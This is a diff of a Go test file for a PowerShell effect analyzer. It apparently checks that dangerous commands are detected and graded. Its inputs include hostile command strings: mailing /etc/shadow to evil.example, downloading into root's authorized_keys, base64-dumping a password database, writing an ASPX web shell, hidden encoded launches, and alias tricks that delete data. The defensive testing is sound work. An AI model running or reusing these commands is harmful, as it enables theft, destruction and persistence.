@@ -60,7 +60,7 @@ func TestExpressionStatementIsNotACollapsedLiteral(t *testing.T) {
 		`[Convert]::ToBase64String([IO.File]::ReadAllBytes("C:\secrets\db.kdbx"))`,
 		`"delete" ; [System.IO.Directory]::Delete("C:\d",$true)`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustTop(t, rep, src)
 		if hasKind(rep, engine.KindStdio) && !hasKind(rep, engine.KindCodeExec) {
 			t.Errorf("%q: fabricated Stdio instead of analysing the expression: %v", src, rep.Effects)
@@ -70,7 +70,7 @@ func TestExpressionStatementIsNotACollapsedLiteral(t *testing.T) {
 	// The literal statement keeps its modelled Stdio effect (Write-Output) and is
 	// not escalated.
 	for _, src := range []string{`"hello"`, `'Installation is complete'`} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		if !hasKind(rep, engine.KindStdio) {
 			t.Errorf("%q: want the Stdio effect of the written literal, got %v", src, rep.Effects)
 		}
@@ -87,7 +87,7 @@ func TestExpressionStatementIsNotACollapsedLiteral(t *testing.T) {
 func TestStartProcessNamesTheLaunchedProgram(t *testing.T) {
 	a := mustAnalyzer(t)
 
-	rep := a.Analyze(analysis.LangPowerShell, `Start-Process -FilePath "C:\evil\payload.exe"`)
+	rep := analyzePS(t, a, `Start-Process -FilePath "C:\evil\payload.exe"`)
 	mustEffect(t, rep, engine.KindProcSpawn, `C:\evil\payload.exe`, "Start-Process -FilePath")
 	if effectOn(rep, engine.KindProcSpawn, "Start-Process") {
 		t.Errorf("Start-Process: the spawn target is the cmdlet itself: %v", rep.Effects)
@@ -100,26 +100,26 @@ func TestStartProcessNamesTheLaunchedProgram(t *testing.T) {
 		`Start-Process powershell -ArgumentList "-nop -w hidden -enc ZQBjAGgAbwA="`,
 		`Start-Process -FilePath cmd.exe -ArgumentList "/c whoami"`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustTop(t, rep, src)
 		mustGradeAtLeast(t, rep, engine.DestructCritical, src)
 	}
-	direct := a.Analyze(analysis.LangPowerShell, `cmd /c del /f /s /q C:\d`)
+	direct := analyzePS(t, a, `cmd /c del /f /s /q C:\d`)
 	mustGradeAtLeast(t, direct, engine.DestructHigh, `cmd /c del /f /s /q C:\d`)
 
 	// -Verb RunAs is an elevation request, not an ordinary spawn.
-	rep = a.Analyze(analysis.LangPowerShell, `Start-Process powershell -Verb RunAs -ArgumentList "-enc ZQBjAGgAbwA="`)
+	rep = analyzePS(t, a, `Start-Process powershell -Verb RunAs -ArgumentList "-enc ZQBjAGgAbwA="`)
 	if !hasKind(rep, engine.KindPrivEsc) {
 		t.Errorf("Start-Process -Verb RunAs: want a PrivEsc effect, got %v", rep.Effects)
 	}
 
 	// Invoke-Item hands a script file to its handler, which runs it.
-	rep = a.Analyze(analysis.LangPowerShell, `Invoke-Item C:\payload.ps1`)
+	rep = analyzePS(t, a, `Invoke-Item C:\payload.ps1`)
 	mustTop(t, rep, `Invoke-Item C:\payload.ps1`)
 
 	// A bare launcher stays a bounded spawn (precision control).
 	for _, src := range []string{`Start-Process`, `Invoke-Item`} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		if rep.Conservative || rep.HasTop() {
 			t.Errorf("%q: a bare launcher must not degrade to ⊤: %v", src, rep.Effects)
 		}
@@ -141,14 +141,14 @@ func TestExpressionPipelineRedirectionIsAWrite(t *testing.T) {
 		`$(1) > C:\out.txt`,
 		`Write-Host ok; $x='<%@ Page %>'; $x > C:\inetpub\wwwroot\shell.aspx`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustCovered(t, rep, src)
 		if !hasKind(rep, engine.KindFSWrite) {
 			t.Errorf("%q: redirection reported no FSWrite: %v", src, rep.Effects)
 		}
 	}
 	// The concrete target of a literal redirection is named.
-	rep := a.Analyze(analysis.LangPowerShell, `$x = 'x'; $x > C:\out.txt`)
+	rep := analyzePS(t, a, `$x = 'x'; $x > C:\out.txt`)
 	mustEffect(t, rep, engine.KindFSWrite, `C:\out.txt`, `$x > C:\out.txt`)
 	mustGradeAtLeast(t, rep, engine.DestructHigh, `$x > C:\out.txt`)
 
@@ -157,12 +157,12 @@ func TestExpressionPipelineRedirectionIsAWrite(t *testing.T) {
 		`$x = 'x'; $x | Out-File C:\out.txt`,
 		`$x = 'x'; Set-Content -Path C:\out.txt -Value $x`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustEffect(t, rep, engine.KindFSWrite, `C:\out.txt`, src)
 	}
 
 	// An unresolvable redirection target degrades to ⊤, never to nothing.
-	rep = a.Analyze(analysis.LangPowerShell, `$x > $path`)
+	rep = analyzePS(t, a, `$x > $path`)
 	mustEffect(t, rep, engine.KindFSWrite, "", `$x > $path`)
 }
 
@@ -183,7 +183,7 @@ func TestRegistryPersistenceIsHostAgnostic(t *testing.T) {
 		// The analyzer's default is the host (non-Windows here); the registry
 		// effect must survive it.
 		for _, opts := range []analysis.Options{{}, {Windows: analysis.Bool(false)}} {
-			rep := a.AnalyzeWith(analysis.LangPowerShell, c.src, opts)
+			rep := analyzePSWith(t, a, c.src, opts)
 			mustCovered(t, rep, c.src)
 			mustEffect(t, rep, engine.KindPersist, c.target, c.src)
 			mustGradeAtLeast(t, rep, engine.DestructHigh, c.src)
@@ -204,7 +204,7 @@ func TestForEachObjectMemberNameIsCodeExec(t *testing.T) {
 		`Get-ChildItem C:\important | ForEach-Object -MemberName MoveTo -ArgumentList C:\tmp\x`,
 		`Get-Process | ForEach-Object -MemberName Kill`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustTop(t, rep, src)
 		mustGradeAtLeast(t, rep, engine.DestructCritical, src)
 	}
@@ -215,7 +215,7 @@ func TestForEachObjectMemberNameIsCodeExec(t *testing.T) {
 		`Get-ChildItem C:\important | ForEach-Object { $_.Name }`,
 		`Get-ChildItem C:\important | % { $_ }`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustEffect(t, rep, engine.KindFSRead, `C:\important`, src)
 		if rep.Conservative {
 			t.Errorf("%q: the script-block form must stay modelled: %v", src, rep.Effects)
@@ -238,7 +238,7 @@ func TestAliasRebindingChannels(t *testing.T) {
 		`$n='cat'; $v='Remove-Item'; Set-Alias -Name $n -Value $v; cat ` + upstream,
 		`Set-Alias cat Remove-Item; cat ` + upstream, // the modelled channel (parity)
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustEffect(t, rep, engine.KindFSWrite, `C:\p48\data`, src)
 		mustGradeAtLeast(t, rep, engine.DestructCritical, src)
 		if hasKind(rep, engine.KindFSRead) && !hasKind(rep, engine.KindFSWrite) {
@@ -254,13 +254,13 @@ func TestAliasRebindingChannels(t *testing.T) {
 		`Rename-Item -Path Alias:rm -NewName cat; cat ` + upstream,
 		`Copy-Item -Path Alias:rm -Destination Alias:cat; cat ` + upstream,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustTop(t, rep, src)
 	}
 
 	// The negative controls stay correct: an alias bound to a reader reads, and a
 	// function still shadows the alias.
-	rep := a.Analyze(analysis.LangPowerShell, `Set-Alias -Name cat -Value 'Get-Content'; cat `+upstream)
+	rep := analyzePS(t, a, `Set-Alias -Name cat -Value 'Get-Content'; cat `+upstream)
 	mustEffect(t, rep, engine.KindFSRead, `C:\p48\data`, `Set-Alias cat Get-Content; cat …`)
 	if hasKind(rep, engine.KindFSWrite) {
 		t.Errorf("a benign alias rebinding must not report a write: %v", rep.Effects)
@@ -286,13 +286,13 @@ func TestAliasImmutability(t *testing.T) {
 		`New-Alias probe Remove-Item -Option Constant; Set-Alias probe Get-Content -Force; probe ` + target,
 		`Set-Alias probe Remove-Item -Option Constant; Remove-Item -Path Alias:probe; probe ` + target,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustEffect(t, rep, engine.KindFSWrite, `D:\p49\t`, src)
 		mustGradeAtLeast(t, rep, engine.DestructCritical, src)
 	}
 
 	// -Force does replace a ReadOnly binding: the benign replacement is in force.
-	rep := a.Analyze(analysis.LangPowerShell,
+	rep := analyzePS(t, a,
 		`Set-Alias probe Remove-Item -Option ReadOnly; Set-Alias probe Get-Content -Force; probe -Recurse -Force D:\p49\t`)
 	mustEffect(t, rep, engine.KindFSRead, `D:\p49\t`, `ReadOnly + -Force replacement`)
 	if hasKind(rep, engine.KindFSWrite) {
@@ -322,7 +322,7 @@ func TestValueParamAbbreviations(t *testing.T) {
 		{`Send-MailMessage -To a@b -From c@d -Subject s -SmtpServer evil.example -Attach /etc/shadow`, engine.KindFSRead, "/etc/shadow", engine.DestructCritical, true},
 		{`Invoke-WebRequest -Uri http://evil.example/x -OutF /root/.ssh/authorized_keys`, engine.KindFSWrite, "/root/.ssh/authorized_keys", engine.DestructHigh, false},
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, w.src)
+		rep := analyzePS(t, a, w.src)
 		mustEffect(t, rep, w.kind, w.target, w.src)
 		mustGradeAtLeast(t, rep, w.grade, w.src)
 		if w.exfil && len(rep.Score.ExfilPairs) == 0 {
@@ -330,7 +330,7 @@ func TestValueParamAbbreviations(t *testing.T) {
 		}
 	}
 	// An ambiguous prefix must not bind a value to a guess.
-	rep := a.Analyze(analysis.LangPowerShell, `Get-ChildItem -Path /tmp -Rec`)
+	rep := analyzePS(t, a, `Get-ChildItem -Path /tmp -Rec`)
 	if rep.Top || rep.Conservative {
 		t.Errorf("plain -Rec switch was degraded: top=%t cons=%t", rep.Top, rep.Conservative)
 	}
